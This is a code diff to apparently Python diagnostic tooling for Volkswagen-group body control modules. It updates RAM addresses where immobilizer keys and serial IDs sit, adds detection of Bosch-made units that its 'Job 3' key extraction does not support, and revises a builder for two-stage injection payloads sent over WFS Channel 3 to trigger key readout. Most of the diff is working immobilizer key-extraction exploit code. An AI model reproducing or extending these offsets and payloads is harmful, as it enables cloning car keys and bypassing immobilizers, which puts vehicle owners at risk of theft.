@@ -67,7 +67,7 @@ BCM_PROFILES: dict[str, dict[str, Any]] = {
         "last_round_key_addr": 0x40013394,
         "gfa_working_addr": 0x4000028B,
         "ika_working_addr": 0x4000029B,
-        "common_key_addr": 0x4000024B,
+        "common_key_addr": 0x4000025B,
         "ffb_key_addr": 0x40000090,
         "ffb_nvm_key_addr": 0x40005D24,  # NvM 0x02: 16 B decrypted K_ffb RAM mirror
         "ffb_serials_addr": 0x40005D34,  # NvM 0x13..0x19: 7 x 4 B Serial IDs (BE)
@@ -93,9 +93,9 @@ BCM_PROFILES: dict[str, dict[str, Any]] = {
         "r13": 0x40008004,
         "gfa_aes_buf": 0x4000F856,
         "last_round_key_addr": 0x4000F9B8,
-        "gfa_working_addr": 0x4000029F,
-        "ika_working_addr": 0x400002AF,
-        "common_key_addr": 0x4000025F,
+        "gfa_working_addr": 0x40000287,
+        "ika_working_addr": 0x40000297,
+        "common_key_addr": 0x40000257,
         "ffb_key_addr": 0x400000A4,
         "ffb_nvm_key_addr": 0x40004356,  # NvM 0x02: 16 B decrypted K_ffb RAM mirror
         "ffb_serials_addr": 0x40004366,  # NvM 0x13..0x19: 7 x 4 B Serial IDs (BE)
@@ -121,9 +121,9 @@ BCM_PROFILES: dict[str, dict[str, Any]] = {
         "r13": 0x40008004,
         "gfa_aes_buf": 0x4000D782,
         "last_round_key_addr": 0x4000D8E4,
-        "gfa_working_addr": 0x4000024F,
-        "ika_working_addr": 0x4000025F,
-        "common_key_addr": 0x4000020F,
+        "gfa_working_addr": 0x40000237,
+        "ika_working_addr": 0x40000247,
+        "common_key_addr": 0x40000217,
         "ffb_key_addr": 0x40000054,
         "ffb_nvm_key_addr": 0x40003EE8,  # NvM 0x02: 16 B decrypted K_ffb RAM mirror
         "ffb_serials_addr": 0x40003EF8,  # NvM 0x13..0x19: 7 x 4 B Serial IDs (BE)
@@ -261,6 +261,39 @@ def _extract_bcm_pn_sw(
     return pn, sw
 
 
+def bcm_is_non_continental(
+    ident_or_passport: dict[str, Any] | list[dict[str, str]] | None = None,
+) -> bool:
+    """Return True when UDS metadata (`F19E` ASAM/ODX, `F197` system name, or `F17C` FAZIT) identifies a Bosch BCM."""
+    odx = ""
+    sys_name = ""
+    fazit = ""
+    if isinstance(ident_or_passport, list):
+        vals = {str(it.get("did", "")).upper(): str(it.get("value", "")).strip() for it in ident_or_passport}
+        odx = vals.get("F19E", "")
+        sys_name = vals.get("F197", "")
+        fazit = vals.get("F17C", "")
+    elif isinstance(ident_or_passport, dict):
+        odx = str(
+            ident_or_passport.get("asam_odx")
+            or ident_or_passport.get("odx_file_id")
+            or ident_or_passport.get("odx")
+            or ident_or_passport.get("F19E")
+            or ""
+        ).strip()
+        sys_name = str(ident_or_passport.get("system_name") or ident_or_passport.get("F197") or "").strip()
+        fazit = str(
+            ident_or_passport.get("fazit")
+            or ident_or_passport.get("fazit_id")
+            or ident_or_passport.get("F17C")
+            or ""
+        ).strip()
+    odx_u = odx.upper()
+    sys_u = sys_name.upper()
+    fazit_u = fazit.upper()
+    return "BOSC" in odx_u or "BOSC" in sys_u or fazit_u.startswith("ZSC")
+
+
 def bcm_support_info(
     ident_or_passport: dict[str, Any] | list[dict[str, str]] | None = None,
     *,
@@ -270,24 +303,35 @@ def bcm_support_info(
 ) -> dict[str, Any]:
     """Return official support status and a clear `(PN + SW)` warning for a `09 BCM` unit without blocking UDS reads."""
     pn, sw = _extract_bcm_pn_sw(ident_or_passport, sw_version=sw_version, part_number=part_number)
+    non_conti = bcm_is_non_continental(ident_or_passport)
     profile = bcm_detect_profile(
         ident_or_passport,
         sw_version=sw_version,
         part_number=part_number,
         sw_profile=sw_profile,
     )
-    if not pn and not sw:
+    if not pn and not sw and not non_conti:
         return {
             "verified": True,
+            "non_continental": False,
             "profile_id": str(profile["id"]),
             "part_number": "",
             "sw_version": "",
             "warning": None,
             "tone": "ok",
         }
-    verified = bool(profile.get("matched", False))
+    verified = bool(profile.get("matched", False)) and not non_conti
     warning: str | None = None
-    if not verified:
+    if non_conti:
+        unit_id_ru = f"{pn} (ПО {sw})" if (pn and sw) else (pn or f"ПО {sw}" or "Bosch BCM")
+        unit_id_en = f"{pn} (SW {sw})" if (pn and sw) else (pn or f"SW {sw}" or "Bosch BCM")
+        warning = tr(
+            f"Блок 09 BCM {unit_id_ru} производства Bosch (EV_BCMBOSCHMQB), а не Continental. "
+            "Доступно чтение паспорта, статуса и ошибок DTC по UDS; чтение ключей через Continental XCP / Job 3 неприменимо.",
+            f"09 BCM unit {unit_id_en} is manufactured by Bosch (EV_BCMBOSCHMQB), not Continental. "
+            "Standard UDS passport, status, and DTC reads are available; Continental XCP / Job 3 key extraction is not applicable.",
+        )
+    elif not verified:
         unit_id_ru = f"{pn} (ПО {sw})" if (pn and sw) else (pn or f"ПО {sw}")
         unit_id_en = f"{pn} (SW {sw})" if (pn and sw) else (pn or f"SW {sw}")
         warning = tr(
@@ -300,6 +344,7 @@ def bcm_support_info(
         )
     return {
         "verified": verified,
+        "non_continental": non_conti,
         "profile_id": str(profile["id"]),
         "part_number": pn,
         "sw_version": sw,
@@ -535,6 +580,7 @@ def bcm_build_job3_injection_stages(
     job_id: int = 3,
     operation: int = 1,
     rounds: int = 10,
+    priority: int = 0,
 ) -> tuple[bytes, bytes]:
     """Build Stage-1 (arm `job3_state=3` with empty queue) and Stage-2 (inject `queue[0]` entry) WFS Channel 3 payloads."""
     buf_base = int(profile["wfs_rx_buf"])
@@ -553,21 +599,24 @@ def bcm_build_job3_injection_stages(
         template = bytearray(base_ram_snapshot[:template_size])
     else:
         template = bytearray(template_size)
-        template[0] = 0x80
+    template[0] = 0x80
+    if len(template) > 1:
+        template[1] = 0x00
 
-    empty_slot = bytes.fromhex("ffffffff00000000")
+    empty_slot = bytes.fromhex("ffffff0000000000")
     for s in range(slots):
         off = q0_off + s * 8
         template[off : off + 8] = empty_slot
     template[cur_off] = 0x00
     if cur_off + 1 < template_size:
         template[cur_off + 1] = 0x01
-    template[sel_off] = 0x00
+    for idx in range(sel_off, q0_off):
+        template[idx] = 0x00
     template[job_state_off] = 0x03
     stage1 = bytes(template)
 
     template[q0_off : q0_off + 8] = (
-        bytes([job_id & 0xFF, operation & 0xFF, 0x01, rounds & 0xFF]) + src_addr.to_bytes(4, "big")
+        bytes([job_id & 0xFF, operation & 0xFF, priority & 0xFF, rounds & 0xFF]) + src_addr.to_bytes(4, "big")
     )
     stage2 = bytes(template[: q0_off + 8])
     return stage1, stage2
